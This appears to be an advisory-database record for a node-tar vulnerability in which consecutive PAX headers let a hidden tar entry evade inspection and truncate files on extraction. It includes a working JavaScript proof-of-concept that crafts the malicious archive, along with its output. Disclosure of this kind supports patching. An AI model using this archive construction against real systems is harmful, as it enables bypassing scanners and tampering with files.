@@ -1,0 +1,233 @@
+advisory_id: GHSA-p96f-8xj2-g85p
+datasource_id: github_osv/GHSA-p96f-8xj2-g85p
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-p96f-8xj2-g85p/GHSA-p96f-8xj2-g85p.json
+aliases:
+  - CVE-2026-140237
+summary: |
+  node-tar: ReadEntry pending PAX size reapplication permits metadata-body file smuggling
+  ### Summary
+
+  A crafted tar archive containing consecutive PAX headers can make node-tar interpret a block inside a PAX metadata body as a real filesystem entry. Under default options, both `tar.list()` and `tar.extract()` expose the hidden entry, and extraction can truncate an existing file inside the destination directory.
+
+  The issue remains in `tar@7.5.22` and current commit `2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb`. It is a residual path around the PAX intermediary-entry fix released in `7.5.16`.
+
+  ### Details
+
+  The archive uses this sequence:
+
+  ```text
+  block 0: local PAX header, physical body size 10
+  block 1: PAX body containing "10 size=0\n", padded to 512 bytes
+  block 2: second local PAX header, physical body size 512
+  block 3: second PAX metadata body containing a valid header for hidden.txt
+  blocks 4-5: end-of-archive blocks
+  ```
+
+  `Header.decode()` now checks the raw type flag and correctly refuses to apply pending PAX fields to the second PAX header. Its decoded size is therefore the physical value `512`.
+
+  However, [`ReadEntry`
+  ](https://github.com/isaacs/node-tar/blob/2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb/src/read-entry.ts#L45-L50) size initializes its body counters from that correct header, then
+  [`ReadEntry.#slurp()`](https://github.com/isaacs/node-tar/blob/2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb/src/read-entry.ts#L135-L149) copies the pending PAX object onto the entry without an entry-type guard.
+
+  The second PAX entry consequently has inconsistent state:
+
+  ```text
+  entry.meta       = true
+  entry.remain     = 512
+  entry.blockRemain = 512
+  entry.size       = 0
+  ```
+
+  [`Parser` selects the metadata state using the overwritten public
+  `entry.size`](https://github.com/isaacs/node-tar/blob/2a22bfc5d3a432a606d9da0e2d87ba634aa3b1cb/src/parse.ts#L240-L250).
+  When it is zero, neither the `ignore` nor `meta` branch changes the parser state. The next 512-byte block is therefore processed as a tar header instead of being consumed as the second PAX entry's metadata body.
+
+  The closest published advisory is [`GHSA-vmf3-w455-68vh`](https://github.com/isaacs/node-tar/security/advisories/GHSA-vmf3-w455-68vh). Its `7.5.16` fix gates PAX application in `Header.decode()`. This report reaches the same security boundary through the remaining PAX reapplication in `ReadEntry`, which was not exercised by the header-only regression test.
+
+  ### PoC
+
+  Create `package.json`:
+
+  ```json
+  {
+    "private": true,
+    "type": "module",
+    "dependencies": {
+      "tar": "7.5.22"
+    }
+  }
+  ```
+
+  Create `poc.mjs`:
+
+  ```js
+  import fs from 'node:fs'
+  import os from 'node:os'
+  import path from 'node:path'
+  import { Header, extract, list } from 'tar'
+
+  const header = data => {
+    const block = Buffer.alloc(512)
+    new Header(data).encode(block)
+    return block
+  }
+
+  const paxRecord = (key, value) => {
+    const payload = ` ${key}=${value}\n`
+    let length = Buffer.byteLength(payload) + 1
+    while (Buffer.byteLength(String(length)) + Buffer.byteLength(payload) !== length) {
+      length = Buffer.byteLength(String(length)) + Buffer.byteLength(payload)
+    }
+    return Buffer.from(`${length}${payload}`)
+  }
+
+  const firstBody = paxRecord('size', '0')
+  const firstPadding = Buffer.alloc(512)
+  firstBody.copy(firstPadding)
+
+  const archive = Buffer.concat([
+    header({ path: 'pax-1', type: 'ExtendedHeader', size: firstBody.length }),
+    firstPadding,
+    header({ path: 'pax-2', type: 'ExtendedHeader', size: 512 }),
+    header({ path: 'hidden.txt', type: 'File', size: 0, mode: 0o644 }),
+    Buffer.alloc(1024),
+  ])
+
+  const file = path.resolve('poc.tar')
+  const cwd = fs.mkdtempSync(path.join(os.tmpdir(), 'node-tar-poc-'))
+  const victim = path.join(cwd, 'hidden.txt')
+  fs.writeFileSync(file, archive)
+  fs.writeFileSync(victim, 'TRUSTED CONTENT\n')
+
+  const entries = []
+  await list({
+    file,
+    onReadEntry: entry => {
+      entries.push(`${entry.type}: ${entry.path}`)
+      entry.resume()
+    },
+  })
+
+  console.log('listed:', entries)
+  console.log('before:', JSON.stringify(fs.readFileSync(victim, 'utf8')))
+  await extract({ file, cwd })
+  console.log('after:', JSON.stringify(fs.readFileSync(victim, 'utf8')))
+  ```
+
+  Run:
+
+  ```sh
+  npm install
+  node poc.mjs
+  ```
+
+  Observed with Node.js `v24.5.0`:
+
+  ```text
+  listed: [ 'File: hidden.txt' ]
+  before: "TRUSTED CONTENT\n"
+  after: ""
+  ```
+
+  The same archive produces no member listing with GNU tar, is rejected as a damaged archive by libarchive/bsdtar, and is rejected as a non-tar archive by Python `tarfile`. Both asynchronous and synchronous node-tar extraction truncate `hidden.txt`.
+
+  The issue affects all tested 7.x releases (`7.0.0` through `7.5.22`) but did not reproduce in `6.2.1`.
+
+
+  ### Impact
+
+  Applications that inspect attacker-controlled tar archives with a parser that correctly consumes the second PAX metadata body, then extract them with node-tar, can be affected. A member absent from the inspected member set is treated by node-tar as a real entry and can create or truncate a file inside the configured extraction directory. This can bypass archive member allowlists, malware scanning, or policy checks when the inspection and extraction layers use different tar implementations.
+
+  The demonstrated archive does not escape node-tar's extraction directory and does not provide standalone code execution. The issue is an interpretation conflict and file-smuggling primitive; its consequence depends on the role of the overwritten file in the consuming application.
+impacted_packages:
+  - purl: pkg:npm/tar
+    affected_versions: vers:npm/>=7.0.0|<8.0.0
+    fixed_versions: vers:npm/8.0.0
+    affected_packages:
+      - pkg:npm/tar@7.0.0
+      - pkg:npm/tar@7.0.1
+      - pkg:npm/tar@7.1.0
+      - pkg:npm/tar@7.2.0
+      - pkg:npm/tar@7.3.0
+      - pkg:npm/tar@7.4.0
+      - pkg:npm/tar@7.4.1
+      - pkg:npm/tar@7.4.2
+      - pkg:npm/tar@7.4.3
+      - pkg:npm/tar@7.4.4
+      - pkg:npm/tar@7.5.0
+      - pkg:npm/tar@7.5.1
+      - pkg:npm/tar@7.5.2
+      - pkg:npm/tar@7.5.3
+      - pkg:npm/tar@7.5.4
+      - pkg:npm/tar@7.5.5
+      - pkg:npm/tar@7.5.6
+      - pkg:npm/tar@7.5.7
+      - pkg:npm/tar@7.5.8
+      - pkg:npm/tar@7.5.9
+      - pkg:npm/tar@7.5.10
+      - pkg:npm/tar@7.5.11
+      - pkg:npm/tar@7.5.12
+      - pkg:npm/tar@7.5.13
+      - pkg:npm/tar@7.5.14
+      - pkg:npm/tar@7.5.15
+      - pkg:npm/tar@7.5.16
+      - pkg:npm/tar@7.5.17
+      - pkg:npm/tar@7.5.18
+      - pkg:npm/tar@7.5.19
+      - pkg:npm/tar@7.5.20
+      - pkg:npm/tar@7.5.21
+      - pkg:npm/tar@7.5.22
+      - pkg:npm/tar@7.5.23
+      - pkg:npm/tar@7.5.24
+    fixed_packages:
+      - pkg:npm/tar@8.0.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/isaacs/node-tar
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/isaacs/node-tar
+        commit: f351e5b4a8916bc8c8f821d0ad926a17d26ea237
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '6.9'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:L/AC:L/AT:N/PR:N/UI:N/VC:N/VI:H/VA:N/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-p96f-8xj2-g85p/GHSA-p96f-8xj2-g85p.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-436
+references:
+  - url: https://github.com/isaacs/node-tar
+    reference_type:
+    reference_id:
+  - url: https://github.com/isaacs/node-tar/commit/f351e5b4a8916bc8c8f821d0ad926a17d26ea237
+    reference_type:
+    reference_id:
+  - url: https://github.com/isaacs/node-tar/releases/tag/v8.0.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/isaacs/node-tar/security/advisories/GHSA-p96f-8xj2-g85p
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-140237
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-12-02 01:33:14+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.2'
+  risk_score: '3.1'
